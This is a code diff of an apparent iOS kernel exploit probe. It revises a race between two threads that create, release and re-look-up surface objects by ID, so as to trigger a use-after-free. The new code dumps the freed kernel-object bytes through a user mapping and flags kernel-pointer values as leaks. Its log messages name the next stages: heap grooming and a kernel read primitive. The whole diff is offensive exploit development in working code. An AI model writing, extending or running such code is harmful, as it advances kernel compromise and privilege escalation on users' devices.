@@ -43,7 +43,7 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P193_BUILD  @"p193-fetchrace-v1"
+#define P193_BUILD  @"p193-fetchrace-v2-releasedids"
 #define P193_SECONDS 12
 
 static sigjmp_buf p193_jmp;
@@ -92,38 +92,41 @@ static uint64_t p193_magic(uint32_t sid) {
 
 struct p193_shared {
     atomic_bool stop;
-    uint32_t target_sid;      /* held canary surface the racer fetches */
-    uint64_t target_magic;
-    atomic_ulong r1_lookups, r1_lookNull, r1_ucZero, r1_magicMiss;
+    atomic_uint hot_sid;      /* v2: the sid R2 just released (the race id) */
+    atomic_ulong r1_lookups, r1_lookNull, r1_alias, r1_magicMiss;
     atomic_ulong r2_creates, r2_fail;
-    atomic_ulong first_ucZero, first_magicMiss; /* first-anomaly receipts */
-    _Atomic(unsigned long long) first_ucZero_val, first_magicMiss_sid;
+    atomic_bool dump_valid;   /* first freed-object bytes read through the mapping */
+    uint64_t dump[8];
 };
 
 static void *p193_r1(void *u) {
+    /* v2: fetch the sid R2 JUST released. The device law from v1: useCount
+       does not count lookup references on this build (our held canary reads
+       0 at creation), so the uc detector is gone; the detectors are the
+       round-trip id, the magic, and — the payoff — the CONTENT of a dying
+       object: freed-kernel-object bytes read through the user mapping. */
     struct p193_shared *s = (struct p193_shared *)u;
     while (!atomic_load(&s->stop)) {
-        void *f = p193_sfLookup(s->target_sid);
+        uint32_t sid = atomic_load(&s->hot_sid);
+        if (!sid) continue;
+        void *f = p193_sfLookup(sid);
         if (!f) { atomic_fetch_add(&s->r1_lookNull, 1); continue; }
         atomic_fetch_add(&s->r1_lookups, 1);
         volatile int sig = 0;
         if (sigsetjmp(p193_jmp, 1) == 0) {
             p193_in = 1;
-            uint32_t uc = p193_sfUseCount ? p193_sfUseCount(f) : 0;
+            uint32_t rt = p193_sfGetID ? p193_sfGetID(f) : sid;
             void *base = p193_sfBase ? p193_sfBase(f) : NULL;
-            uint64_t w0 = base ? *(volatile uint64_t *)base : 0;
+            uint64_t q0 = base ? *(volatile uint64_t *)base : 0;
             p193_in = 0;
-            if (uc == 0) {   /* we hold a +1 lookup ref: 0 = dead object */
-                unsigned long n = atomic_fetch_add(&s->r1_ucZero, 1);
-                if (n == 0) {
-                    atomic_store(&s->first_ucZero, 1);
-                    atomic_store(&s->first_ucZero_val, (unsigned long long)uc);
-                }
-            }
-            if (base && w0 != s->target_magic) {
+            if (rt != sid) atomic_fetch_add(&s->r1_alias, 1);
+            if (base && q0 != p193_magic(sid)) {
                 unsigned long n = atomic_fetch_add(&s->r1_magicMiss, 1);
-                if (n == 0) atomic_store(&s->first_magicMiss_sid, (unsigned long long)w0);
-                atomic_store(&s->first_magicMiss, 1);
+                if (n == 0 && !atomic_load(&s->dump_valid)) {
+                    volatile uint64_t *w = (volatile uint64_t *)base;
+                    for (int k = 0; k < 8; k++) s->dump[k] = w[k];
+                    atomic_store(&s->dump_valid, true);
+                }
             }
             (void)sig;
         } else {
@@ -143,8 +146,14 @@ static void *p193_r2(void *u) {
         void *f = p193_sfCreate ? p193_sfCreate(d) : NULL;
         if (!f) { atomic_fetch_add(&s->r2_fail, 1); continue; }
         atomic_fetch_add(&s->r2_creates, 1);
+        uint32_t sid = p193_sfGetID ? p193_sfGetID(f) : 0;
         void *base = p193_sfBase ? p193_sfBase(f) : NULL;
-        if (base) *(volatile uint64_t *)base = magic;
+        if (base) {
+            volatile uint64_t *w = (volatile uint64_t *)base;
+            uint64_t m = p193_magic(sid);
+            for (int k = 0; k < 8; k++) w[k] = m;
+        }
+        if (sid) atomic_store(&s->hot_sid, sid);   /* publish, then drop the last ref */
         CFRelease(f);
     }
     if (d) CFRelease(d);
@@ -225,13 +234,11 @@ static void *p193_r2(void *u) {
     CFRelease(d); d = NULL;
 
     {
-        uint32_t target = sids[0];
-        for (int i = 1; i < nHeld; i++) if (sids[i] < target) target = sids[i];
-        L([NSString stringWithFormat:@"--- S2 (self-armed): race on target sid=%u for %d s ---", target, P193_SECONDS]);
+        L([NSString stringWithFormat:@"--- S2 (self-armed): race on RELEASED ids for %d s "
+          @"(the held canaries are the control; v1's uc detector was the baseline, "
+          @"useCount does not count lookup refs on this build) ---", P193_SECONDS]);
 
         struct p193_shared *s = calloc(1, sizeof *s);
-        s->target_sid = target;
-        s->target_magic = p193_magic(target);
         atomic_store(&s->stop, false);
 
         pthread_t t1, t2;
@@ -243,30 +250,40 @@ static void *p193_r2(void *u) {
         atomic_store(&s->stop, true);
         pthread_join(t1, NULL); pthread_join(t2, NULL);
 
-        L([NSString stringWithFormat:@"R1 fetch racer: lookups=%llu null=%llu ucZero=%llu magicMiss=%llu",
+        L([NSString stringWithFormat:@"R1 fetch racer: lookups=%llu null=%llu alias=%llu magicMiss=%llu",
            (unsigned long long)atomic_load(&s->r1_lookups),
            (unsigned long long)atomic_load(&s->r1_lookNull),
-           (unsigned long long)atomic_load(&s->r1_ucZero),
+           (unsigned long long)atomic_load(&s->r1_alias),
            (unsigned long long)atomic_load(&s->r1_magicMiss)]);
         L([NSString stringWithFormat:@"R2 churn: creates=%llu fail=%llu",
            (unsigned long long)atomic_load(&s->r2_creates),
            (unsigned long long)atomic_load(&s->r2_fail)]);
 
         /* ---- S3: the verdict ---- */
-        unsigned long anoms = atomic_load(&s->r1_ucZero) + atomic_load(&s->r1_magicMiss);
+        unsigned long anoms = atomic_load(&s->r1_alias) + atomic_load(&s->r1_magicMiss);
         if (anoms > 0) {
             L(@"=== RECEIPT-CLASS DIVERGENCE ===");
-            L([NSString stringWithFormat:@"  useCount=0 while holding a lookup ref: %llu (the retain-if-alive window opened)",
-               (unsigned long long)atomic_load(&s->r1_ucZero)]);
-            L([NSString stringWithFormat:@"  magic mismatch at the target sid: %llu (first foreign qword 0x%llx)",
-               (unsigned long long)atomic_load(&s->r1_magicMiss),
-               (unsigned long long)atomic_load(&s->first_magicMiss_sid)]);
-            L(@"  occupancy-class evidence for the card. NOT hasKread (kread32 gate). "
+            L([NSString stringWithFormat:@"  id round-trip broke: %llu (lookup handed back a different surface — id reuse/alias window)",
+               (unsigned long long)atomic_load(&s->r1_alias)]);
+            L([NSString stringWithFormat:@"  magic mismatch on a just-released id: %llu", 
+               (unsigned long long)atomic_load(&s->r1_magicMiss)]);
+            if (atomic_load(&s->dump_valid)) {
+                L(@"  the first mismatched read, 8 qwords through the user mapping:");
+                for (int k = 0; k < 8; k++)
+                    L([NSString stringWithFormat:@"    +0x%02x 0x%016llx%s", k * 8,
+                       (unsigned long long)s->dump[k],
+                       ((s->dump[k] >> 32) >= 0xffffffe0 && (s->dump[k] >> 32) <= 0xffffffee) ||
+                       (s->dump[k] >> 32) == 0xfffffe00 ? "   <-- kernel-band" : ""]);
+                L(@"  freed-kernel-object bytes read through the mapping = the "
+                  @"UAF read receipt; kernel-band values above are leak-class.");
+            }
+            L(@"  occupancy/leak-class evidence for the card. NOT hasKread (kread32 gate). "
               @"Next: the reclaim groom + kread via the refcount playbook.");
         } else {
             L(@"no divergence this boot — the window did not open under this "
               @"race shape. Honest negative; re-tap re-rolls it. Next levers: "
-              @"raise R2 churn rate, or race a foreign sid (p082 lane).");
+              @"tighten the release-to-fetch gap (same-CPU pinning), or race "
+              @"a foreign sid (p082 lane).");
         }
         free(s);
     }
